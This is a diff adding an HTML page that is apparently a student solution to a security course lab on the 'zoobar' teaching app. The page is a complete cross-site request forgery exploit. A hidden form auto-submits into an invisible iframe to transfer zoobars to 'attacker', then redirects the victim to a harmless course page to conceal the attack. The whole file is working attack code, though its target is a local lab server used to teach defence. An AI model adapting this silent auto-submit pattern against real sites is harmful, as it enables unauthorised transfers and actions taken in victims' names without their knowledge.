@@ -1,0 +1,46 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title></title>
+</head>
+<body>
+  <form id="csrfForm" method="POST"
+        action="http://localhost:8080/zoobar/index.cgi/transfer"
+        target="sink">
+    <input type="hidden" name="recipient" value="attacker">
+    <input type="hidden" name="zoobars" value="10">
+    <input type="hidden" name="submission" value="Send">
+  </form>
+
+  <iframe name="sink" id="sink"
+          style="visibility:hidden; width:0; height:0; border:0">
+  </iframe>
+
+  <script>
+    (function () {
+      var frame = document.getElementById('sink');
+      var submitted = false;
+      var finished = false;
+
+      function doSubmit() {
+        if (submitted) return;
+        submitted = true;
+        document.getElementById('csrfForm').submit();
+      }
+
+      frame.onload = function () {
+        if (!submitted) {
+          doSubmit();
+        } else if (!finished) {
+          finished = true;
+          window.location.href = 'http://css.csail.mit.edu/6.858/2014/';
+        }
+      };
+
+      // 触发 iframe 初始加载
+      frame.src = 'about:blank';
+    })();
+  </script>
+</body>
+</html>
